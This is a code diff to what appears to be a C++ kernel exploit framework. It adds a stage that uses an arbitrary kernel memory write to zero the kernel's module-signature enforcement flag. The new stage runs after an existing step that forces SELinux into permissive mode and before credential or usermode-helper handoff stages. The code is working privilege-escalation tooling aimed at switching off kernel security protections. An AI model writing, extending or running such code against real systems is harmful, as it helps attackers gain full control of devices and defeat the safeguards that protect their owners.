@@ -19,6 +19,7 @@
 #include "common.h"
 #include "kernel/target.h"
 #include "kernelsnitch/utils.h"
+#include "profile/accessors.hpp"
 #include "profile/macros.h"
 #include "race/threads.hpp"
 #include "route/route_api.hpp"
@@ -2314,6 +2315,48 @@ namespace ghostlock::session::backend {
             return true;
         }
 
+        /* W1s: clear the kernel's module-signature enforcement when the
+         * running kernel enforces it. The knob is readable at runtime
+         * (/sys/module/module/parameters/sig_enforce: Y/N); the profile only
+         * carries the optional image-relative target, so no profile verdict is
+         * added. Runs after W1 (SELinux permissive) and before every handoff
+         * shape (w1_only/umh/credential chain). Best-effort: a missed write
+         * warns and leaves the handoff its own failure path. */
+        template <class M>
+        void module_sig_stage(ExploitSession &session) {
+            const uintptr_t image = ghostlock::profile::sig_enforce_image();
+            if (!image) return;
+            const int32_t state = victim::read_sig_enforce_state();
+            if (state == 0) {
+                pr_info("W1s: module signature enforcement is off; skipping\n");
+                return;
+            }
+            if (state < 0) {
+                pr_warning("W1s: module signature enforcement is unreadable; skipping\n");
+                return;
+            }
+            const uintptr_t target = session.addresses.data_alias(image);
+            if (!target) {
+                pr_warning("W1s: sig_enforce alias unresolved; skipping\n");
+                return;
+            }
+            const bool cleared = retry_write_stage<M>(
+                session,
+                "W1s: sig_enforce",
+                target,
+                static_cast<int32_t>(memory::WriteMode::Zero),
+                /*attempts=*/3,
+                /*settle_usec=*/0,
+                victim::verify_sig_enforce_stage,
+                nullptr,
+                /*leaf=*/1);
+            if (!cleared) {
+                pr_warning("W1s: sig_enforce write did not verify; continuing\n");
+                return;
+            }
+            attack::timer_mark("Write 1s complete");
+        }
+
         /* Stage: W1 SELinux plus the middleware-specific scratch / resident repair. */
         template <class M>
         StageResult w1(ExploitSession &session) {
@@ -2659,6 +2702,7 @@ namespace ghostlock::session::backend {
             case StageResult::Continue:
                 break;
         }
+        module_sig_stage<M>(session);
 
         /* Second way: W1 (SELinux permissive plus the middleware repair) is the
          * whole backend. Returning Done makes the pipeline stop with
